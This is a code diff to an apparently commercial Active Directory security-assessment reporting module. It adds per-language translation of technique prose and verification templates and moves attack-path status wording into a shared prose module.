+def resolve_technique_prose(vuln_key: str | None, *, lang: str | None = None) -> dict[str, Any]:
     """Resolve canonical technique prose for a step from ``VULN_CATALOG``.
 
     ``VULN_CATALOG`` is the single source of truth for *technique* prose —
@@ -12445,6 +13723,8 @@ def resolve_technique_prose(vuln_key: str | None) -> dict[str, Any]:
     Args:
         vuln_key: The catalog join key (``AttackStepCatalogEntry.vuln_key``),
             or ``None`` for an edge that does not represent a vulnerability.
+        lang: Report language; default the active one. Read through the
+            finding catalog's accessor, so the prose is the translated one.
 
     Returns:
         A dict with whichever of ``description``, ``impact``, ``remediation``,
@@ -12454,11 +13734,11 @@ def resolve_technique_prose(vuln_key: str | None) -> dict[str, Any]:
     if not vuln_key:
         return {}
     try:
-        from adscan_internal.pro.reporting.vuln_catalog import VULN_CATALOG
+        from adscan_internal.pro.reporting.vuln_catalog import localized_vuln_entry
     except Exception:
         return {}
-    entry = VULN_CATALOG.get(vuln_key)
-    if not isinstance(entry, dict):
+    entry = localized_vuln_entry(vuln_key, lang=lang)
+    if not entry:
         return {}
     prose: dict[str, Any] = {}
     for field_name in (
@@ -12474,7 +13754,8 @@ def resolve_technique_prose(vuln_key: str | None) -> dict[str, Any]:
     return prose
 
 
-_VERIFICATION_BY_VULN_KEY: dict[str, dict[str, Any]] | None = None
+#: Language code to its ``vuln_key`` -> verification-template index.
+_VERIFICATION_BY_VULN_KEY: dict[str, dict[str, dict[str, Any]]] = {}
 
 
 def _template_signature(items: list[dict[str, Any]]) -> tuple[tuple[str, str, str], ...]:
@@ -12485,8 +13766,8 @@ def _template_signature(items: list[dict[str, Any]]) -> tuple[tuple[str, str, st
     )
 
 
-def _verification_index_by_vuln_key() -> dict[str, dict[str, Any]]:
-    """Build (once) the ``vuln_key`` -> verification-template index.
+def _verification_index_by_vuln_key(lang: str | None = None) -> dict[str, dict[str, Any]]:
+    """Build (once per language) the ``vuln_key`` -> verification-template index.
 
     Reads the FINAL ``ATTACK_STEP_CATALOG`` entries through
     :func:`verification_template_for_entry`, so an authored block and a block
@@ -12503,26 +13784,39 @@ def _verification_index_by_vuln_key() -> dict[str, dict[str, Any]]:
     honest. An object-class-aware ACL exploit is never served at finding level
     (the finding has no single target class). The rule reads only catalog
     content, never dict order, so it is stable.
+
+    Agreement is always decided on the ENGLISH templates; a translated index
+    then serves the same relation's translated items. Two relations whose
+    English intros agree may be translated with different words, and that must
+    never drop a command from the translated report.
     """
-    global _VERIFICATION_BY_VULN_KEY
-    if _VERIFICATION_BY_VULN_KEY is not None:
-        return _VERIFICATION_BY_VULN_KEY
-    candidates: dict[str, list[dict[str, Any]]] = {}
+    from adscan_core.reporting.i18n.languages import resolve_language_code  # noqa: PLC0415
+    from adscan_core.reporting.i18n.runtime import active_report_language  # noqa: PLC0415
+
+    code = active_report_language() if lang is None else resolve_language_code(lang)
+    if code in _VERIFICATION_BY_VULN_KEY:
+        return _VERIFICATION_BY_VULN_KEY[code]
+    candidates: dict[str, list[tuple[dict[str, Any], dict[str, Any]]]] = {}
     for entry in ATTACK_STEP_CATALOG.values():
         if not entry.vuln_key:
             continue
         template = verification_template_for_entry(entry)
         if not (template.get("verify") or template.get("exploit")):
             continue
-        candidates.setdefault(entry.vuln_key, []).append(template)
+        shown = (
+            template
+            if code == SOURCE_LANGUAGE
+            else verification_template_for_entry(localized_step_entry(entry, code))
+        )
+        candidates.setdefault(entry.vuln_key, []).append((template, shown))
     index: dict[str, dict[str, Any]] = {}
-    for vuln_key, templates in candidates.items():
+    for vuln_key, pairs in candidates.items():
         merged: dict[str, Any] = {"verify": [], "exploit": [], "references": []}
         for kind in ("verify", "exploit"):
             for platform in ("windows", "linux"):
                 signatures = set()
                 chosen: list[dict[str, Any]] = []
-                for template in templates:
+                for template, shown in pairs:
                     items = [
                         i for i in template.get(kind) or [] if i.get("platform") == platform
                     ]
@@ -12532,22 +13826,24 @@ def _verification_index_by_vuln_key() -> dict[str, dict[str, Any]]:
                         # A relation with nothing for this slot does not veto
                         # the relations that agree on it.
                         signatures.add(_template_signature(items))
-                        chosen = items
+                        chosen = [
+                            i for i in shown.get(kind) or [] if i.get("platform") == platform
+                        ]
                 if ("builder", _ACL_ABUSE_BUILDER) in signatures:
                     continue
                 if len(signatures) == 1:
                     merged[kind].extend(chosen)
         seen_urls: set[str] = set()
-        for template in templates:
-            for ref in template.get("references") or []:
+        for _template, shown in pairs:
+            for ref in shown.get("references") or []:
                 url = str(ref.get("url") or "")
                 if url and url not in seen_urls:
                     seen_urls.add(url)
                     merged["references"].append(dict(ref))
         if merged["verify"] or merged["exploit"]:
             index[vuln_key] = merged
-    _VERIFICATION_BY_VULN_KEY = index
-    return _VERIFICATION_BY_VULN_KEY
+    _VERIFICATION_BY_VULN_KEY[code] = index
+    return index
 
 
 def _finding_placeholders(values: dict[str, str] | None) -> dict[str, str]:
@@ -12672,11 +13968,16 @@ def build_step_knowledge(step: dict[str, Any]) -> dict[str, Any] | None:
     if not isinstance(step, dict):
         return None
     relation_raw = step.get("action") or step.get("relation") or step.get("type") or ""
-    entry = get_attack_step_entry(str(relation_raw))
+    entry = _localized_step_entry_for(str(relation_raw))
     if entry is None:
         return None
     narrative = render_step_narrative(step) or (entry.narrative_template or "")
-    edge_summary = entry.description or ""
+    # What the step yields depends on its target for some relations (local
+    # administrator on a member computer, a compromise on a writable domain
+    # controller or a group): the one-line summary says which.
+    edge_summary = arrival_step_summary(
+        str(relation_raw), step.get("details") if isinstance(step.get("details"), dict) else None
+    ) or (entry.description or "")
     prose = resolve_technique_prose(entry.vuln_key)
     knowledge: dict[str, Any] = {
         # Canonical technique prose from VULN_CATALOG; falls back to the edge
@@ -12715,55 +14016,35 @@ def build_step_knowledge(step: dict[str, Any]) -> dict[str, Any] | None:
         value = prose.get(field_name)
         if value:
             knowledge[field_name] = value
+    if knowledge.get("remediation_options"):
+        # The finding catalog conditions some runbook items on the variant of
+        # the weakness (classic constrained delegation today). Resolve them for
+        # THIS step at the same seam the finding resolves them, or the step
+        # card carries the authoring markers and every alternative wording.
+        from adscan_core.reporting.constrained_delegation import (  # noqa: PLC0415
+            filter_options_for_step_details,
+        )
+
+        knowledge["remediation_options"] = filter_options_for_step_details(
+            knowledge["remediation_options"], step.get("details")
+        )
     return knowledge
 
 
-_STATUS_PHRASE: dict[str, str] = {
-    "exploited": "was successfully exploited during active testing",
-    "attempted": "was probed but not fully executed in the engagement window",
-    # A "blocked" path is one ADscan withheld from live execution for safety (a
-    # destructive/disruptive technique). Never phrased as "a control stopped it" —
-    # ADscan validates exposure, not defensive tooling. This is the
-    # position-blind fallback; a path carrying the safety MARKER gets one of the
-    # two position-specific phrases below instead, because a terminal and a
-    # mid-chain abstention are different stories.
-    "blocked": "was withheld from live execution as a safety precaution",
-    "closed_by_configuration": (
-        "targets an avenue your environment's configuration already closes"
-    ),
-    # A validated SEGMENT. Never folded into "probed but not fully executed":
-    # a step of this chain ran successfully against the live environment, which
-    # is materially stronger evidence than an attempt that went nowhere.
-    "partial": (
-        "had part of its chain validated by live execution, but was not run end-to-end"
-    ),
-    # No reachable surface to test the avenue, so its exposure is unknown
-    # rather than mapped. Deliberately NOT "a viable route": that claimed more
-    # than the engagement observed, and it contradicted the card's own badge.
-    "unsupported": (
-        "was not assessed in this engagement: no reachable surface was "
-        "available to test the avenue"
-    ),
-    "theoretical": "is a theoretical route derived from configuration analysis",
-}
+#: The closing sentence of a path summary per status, and per position of a
+#: safety abstention (``attack_step_prose``). A ``blocked`` path is one ADscan
+#: withheld from live execution for safety; never "a control stopped it".
+_STATUS_SENTENCE: dict[str, str] = _prose.PATH_STATUS_SENTENCES
+_SAFETY_ABSTENTION_POSITION_SENTENCE: dict[str, str] = _prose.PATH_SAFETY_POSITION_SENTENCES
 
-#: Position-specific phrasing for a route carrying the safety marker. The status
-#: token says WHAT ADscan decided; these say WHERE the decision fell, which is
-#: the difference between a route whose only unexecuted act is its last one and a
-#: route nobody walked past the middle. Neither claims the chain was validated:
-#: on a real route the hops before the withheld one are frequently derived from
-#: configuration too, so "validated up to" would be an overclaim.
+#: The status phrase inside "This attack path ...", kept for the doctrine tests.
+_STATUS_PHRASE: dict[str, str] = {
+    key: sentence.removeprefix("This attack path ").removesuffix(".")
+    for key, sentence in _STATUS_SENTENCE.items()
+}
 _SAFETY_ABSTENTION_POSITION_PHRASE: dict[str, str] = {
-    "terminal": (
-        "ends at a step ADscan deliberately did not execute, because running it "
-        "would disrupt production. Only that final act was declined, so the "
-        "exposure stands"
-    ),
-    "mid_chain": (
-        "passes through a step ADscan deliberately did not execute, because "
-        "running it would disrupt production, so the hops beyond that point were "
-        "not walked"
-    ),
+    key: sentence.removeprefix("This attack path ").removesuffix(".")
+    for key, sentence in _SAFETY_ABSTENTION_POSITION_SENTENCE.items()
 }
 
 
@@ -12800,8 +14081,6 @@ def render_path_summary(path: dict[str, Any], domain: str = "") -> str:
         status_raw = "exploited"
     elif status_raw in {"failed", "error"}:
         status_raw = "attempted"
-    elif status_raw == "unavailable":
-        status_raw = "unsupported"
 
     # Resolve display names for the endpoints
     source = str(path.get("source") or "").strip()
@@ -12830,9 +14109,9 @@ def render_path_summary(path: dict[str, Any], domain: str = "") -> str:
     source_is_placeholder = not source
     target_is_placeholder = not target
     if source_is_placeholder:
-        source = "an unprivileged foothold"
+        source = _prose.path_source_fallback()
     if target_is_placeholder:
-        target = "the target principal"
+        target = _prose.path_target_fallback()
 
     # Collect unique technique labels in path order. This is client-facing
     # narrative prose, so it uses the BUSINESS phrase ("Credentials in a
@@ -12864,11 +14143,10 @@ def render_path_summary(path: dict[str, Any], domain: str = "") -> str:
         techniques.append(lbl)
 
     step_count = len([s for s in steps if isinstance(s, (dict, str))])
-    step_word = "step" if step_count == 1 else "steps"
-    status_phrase = _STATUS_PHRASE.get(status_raw, _STATUS_PHRASE["theoretical"])
+    status_sentence = _STATUS_SENTENCE.get(status_raw, _STATUS_SENTENCE["theoretical"])
     if status_raw == "blocked":
         # Reconcile the sentence with the badge. A ``blocked`` path carrying the
-        # safety marker is restraint, and the phrase states WHERE the withheld
+        # safety marker is restraint, and the sentence states WHERE the withheld
         # step sits. A ``blocked`` path with NO marker is not restraint at all:
         # ADscan never attributes a non-execution to a control in the client's
         # environment, so it reads as an execution that did not complete, the
@@ -12879,35 +14157,26 @@ def render_path_summary(path: dict[str, Any], domain: str = "") -> str:
 
         position = safety_abstention_position(path)
         if position:
-            status_phrase = _SAFETY_ABSTENTION_POSITION_PHRASE.get(
-                position, _STATUS_PHRASE["blocked"]
+            status_sentence = _SAFETY_ABSTENTION_POSITION_SENTENCE.get(
+                position, _STATUS_SENTENCE["blocked"]
             )
         else:
-            status_phrase = _STATUS_PHRASE["attempted"]
-
-    source_phrase = source if source_is_placeholder else source
-    target_phrase = target if target_is_placeholder else target
+            status_sentence = _STATUS_SENTENCE["attempted"]
 
     parts: list[str] = []
     if len(nodes) >= 2:
         parts.append(
-            f"Starting from {source_phrase}, an attacker can reach "
-            f"{target_phrase} in {step_count} {step_word}."
+            _prose.path_reach_sentence(source=source, target=target, step_count=step_count)
         )
     else:
-        parts.append(f"This path targets {target_phrase}.")
+        parts.append(_prose.path_target_sentence(target))
 
-    if techniques:
-        if len(techniques) == 1:
-            parts.append(f"The path abuses {techniques[0]}.")
-        elif len(techniques) == 2:
-            parts.append(f"The path chains {techniques[0]} and {techniques[1]}.")
-        else:
-            head = ", ".join(techniques[:-1])
-            parts.append(f"The path chains {head}, and {techniques[-1]}.")
+    techniques_sentence = _prose.path_techniques_sentence(techniques)
+    if techniques_sentence:
+        parts.append(techniques_sentence)
 
-    parts.append(f"This attack path {status_phrase}.")
-    return " ".join(parts)
+    parts.append(_prose.path_status_sentence(status_sentence))
+    return join_sentences(parts)
 
 
 def _install_step_state_provider() -> None:
@@ -12920,3 +14189,28 @@ def _install_step_state_provider() -> None:
 
 
 _install_step_state_provider()
+
+
+def _register_step_overlay_catalog() -> None:
+    """Make the step catalog's translations visible to guard 4 and ``scripts/i18n_stale.py``."""
+    from adscan_core.reporting.i18n.catalog_overlay import (  # noqa: PLC0415
+        TRANSLATABLE_STEP_FIELDS,
+        OverlayCatalog,
+        register_overlay_catalog,
+    )
+
+    register_overlay_catalog(
+        OverlayCatalog(
+            name=_STEP_OVERLAY_CATALOG,
+            id_prefix="step:",
+            schema=TRANSLATABLE_STEP_FIELDS,
+            english=lambda: {
+                relation: step_translatable_source(entry)
+                for relation, entry in ATTACK_STEP_CATALOG.items()
+            },
+            packages=lambda: _step_overlay_packages(),  # late-bound, so a test can swap the index
+        )
+    )
+
+
+_register_step_overlay_catalog()
